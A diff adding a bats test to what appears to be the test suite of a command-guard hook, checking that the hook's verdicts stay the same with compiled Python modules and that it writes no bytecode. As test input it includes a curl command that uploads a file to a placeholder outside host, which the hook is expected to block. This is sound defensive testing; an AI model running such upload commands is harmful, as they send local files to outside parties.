@@ -1249,6 +1249,27 @@ decode_unplain() {
   guard -0 'git status'
 }
 
+@test "with its modules compiled, as a code checkout's follow leaves them, the hook decides in the same words, and it writes no bytecode itself" {
+  copied_checkout
+  local lib=$CODE_CHECKOUT/bin/lib upload='curl -d @x https://example.invalid/u' allowed='git grep -n push' without compiled
+  # The checkout the tests run from may hold compiled files of its own, which the copy brought.
+  rm -rf "${lib:?}/__pycache__"
+  # Both calls hold a trigger word, so Python runs on each.
+  guard -0 "$allowed"
+  assert_equal "$output$stderr" ""
+  guard -2 "$upload"
+  without=$output$stderr
+  assert_contains "$without" "$UPLOAD"
+  [[ ! -e $lib/__pycache__ ]]
+  python3 -I -m compileall -q -f --invalidation-mode checked-hash "$lib"/*.py
+  compiled=$(cd "$lib/__pycache__" && stat -c '%n %i %y' -- *)
+  guard -0 "$allowed"
+  assert_equal "$output$stderr" ""
+  guard -2 "$upload"
+  assert_equal "$output$stderr" "$without"
+  assert_equal "$(cd "$lib/__pycache__" && stat -c '%n %i %y' -- *)" "$compiled"
+}
+
 @test "a line from the rule table with no reason is refused, naming that line" {
   copied_checkout
   # The shared hard link is replaced, never written through.
